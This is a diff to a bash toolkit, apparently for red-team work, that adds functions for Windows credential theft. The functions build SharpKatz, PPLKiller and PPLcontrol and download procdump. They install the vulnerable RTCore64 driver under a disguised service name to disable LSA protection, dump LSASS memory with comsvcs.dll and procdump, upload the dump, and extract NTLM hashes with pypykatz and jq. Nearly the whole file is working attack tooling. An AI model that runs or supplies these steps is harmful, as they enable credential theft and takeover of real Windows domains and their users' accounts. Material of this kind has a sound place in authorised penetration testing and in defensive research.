@@ -258,3 +258,113 @@ perform_dcsync_mimikatz() {
     echo "get-content $mimikatz_log | Select-String 'aes256_hmac' | ForEach-Object { if (\$_ -match \".*:\s*([a-f0-9]{64})\" ) {\$aes256_hash = \$matches[1] } }"
 
 }
+
+download_sharpkatz() {
+    build_sharpkatz
+}
+
+build_sharpkatz() {
+    local url="https://github.com/b4rtik/SharpKatz/archive/refs/heads/master.zip"
+    download_git_masterzip "$url" "SharpKatz"
+    sed -E -i 's/v4\.0/v4\.8/g' SharpKatz/SharpKatz/SharpKatz.csproj
+    msbuild_use_nuget_restore=true
+    build_windows_msbuild "SharpKatz"
+    unzip -o "$target_build_dir.zip"
+    generate_windows_download "$target_build_dir/SharpKatz.exe" "SharpKatz.exe"
+}
+
+download_pplkiller() {
+    build_pplkiller
+
+}
+
+build_pplkiller() {
+    local url="https://github.com/RedCursorSecurityConsulting/PPLKiller/archive/refs/heads/master.zip"
+    download_git_masterzip "$url" "PPLKiller"
+    local msbuild_platform="x64"
+    local msbuild_output_dir_path=".\\"
+    build_windows_msbuild "PPLKiller"
+    unzip -o "$target_build_dir.zip"
+    cp PPLKiller/driver/RTCore64.sys .
+    cp PPLKiller/driver/RTCore32.sys .
+    generate_windows_download "$target_build_dir/PPLKiller.exe" "PPLKiller.exe"
+    generate_windows_download "RTCore64.sys" 
+    generate_windows_download "RTCore32.sys" 
+
+}
+
+run_pplkiller() {
+    set_windows_temp_dir
+    echo "mkdir -p c:\\windows\\system32\\config\\systemprofile\\AppData\\Local\\Temp"
+    echo "copy RTCore64.sys c:\\windows\\system32\\config\\systemprofile\\AppData\\Local\\Temp\\RTCore64.sys"
+    echo "copy RTCore64.sys $temp_dir\\"
+    echo "sc.exe create RTCore64 type= kernel start= auto binPath= $temp_dir\\RTCore64.sys DisplayName= \"Micro - Star MSI Afterburner\""
+    echo "net start RTCore64"
+    echo ".\PPLKiller.exe /installDriver"
+    echo ".\PPLKiller.exe /disableLSAProtection"
+}
+
+download_pplcontrol() {
+    build_pplcontrol
+}
+
+build_pplcontrol() {
+    local url="https://github.com/itm4n/PPLcontrol/archive/refs/heads/master.zip"
+    download_git_masterzip "$url" "PPLcontrol"
+    local msbuild_platform="x64"
+    build_windows_msbuild "PPLcontrol"
+    unzip -o "$target_build_dir.zip"
+    generate_windows_download "$target_build_dir/PPLcontrol.exe" "PPLcontrol.exe"
+}
+
+download_procdump() {
+    if [[ ! -f "/tmp/Procdump.zip" ]]; then
+        wget "https://download.sysinternals.com/files/Procdump.zip" -O /tmp/Procdump.zip >> "$trail_log"
+    fi
+    if [[ ! -f "procdump.exe" ]]; then
+        unzip -u /tmp/Procdump.zip -d /tmp >> "$trail_log"
+        cp /tmp/procdump.exe .
+    fi
+    generate_windows_download procdump.exe  
+
+}
+
+run_dump_lsass() {
+    if [[ -z $target_hostname ]]; then
+        echo "Warning. Set the target_hostname before dumping"
+    fi
+    if [[ -z $target_folder ]]; then
+        target_folder="C:\\Windows\\Tasks"
+    fi
+    echo '$LsassPid = (Get-Process lsass).Id'
+    echo "rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump \$LsassPid $target_folder\\lsass.dmp full"
+    download_procdump
+    echo ".\procdump.exe -accepteula -ma lsass.exe $target_folder\lsass.dmp"
+    upload_file "lsass-$target_hostname.dmp" "$target_folder\\lsass.dmp"
+}
+
+run_pypykatz_lsadump() {
+    if [[ -z $target_hostname ]]; then
+        echo "Warning. Set the target_hostname before running pypykatz"
+    fi
+    local lsass_json="lsass-$target_hostname.json"
+    local lsass_dump="lsass-$target_hostname.dmp"
+    if [[ ! -f "$lsass_dump" ]]; then
+        echo "Warning. lsass dump for $target_hostname not found."
+        return 1
+    fi
+    if [[ ! -f "$lsass_json" ]]; then
+        if [[ ! -f "$lsass_dump" ]]; then
+            echo "Warning. lsass dump for $target_hostname not found."
+            return 1
+        fi
+        pypykatz lsa minidump "$lsass_dump" --json -o "$lsass_json"
+    fi
+    if [[ ! -z $target_username ]]; then
+        jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username == "'$target_username'") |  {username: .username, ntlm: .NThash}' "$lsass_json"
+        ntlm_hash=$(jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username == "'$target_username'") |  .NThash' "$lsass_json" | head -n 1)
+    else
+        jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username != null ) |  {username: .username, ntlm: .NThash}' "$lsass_json"
+    fi
+    echo "NTLM hash for $target_username on $target_hostname: $ntlm_hash"
+}
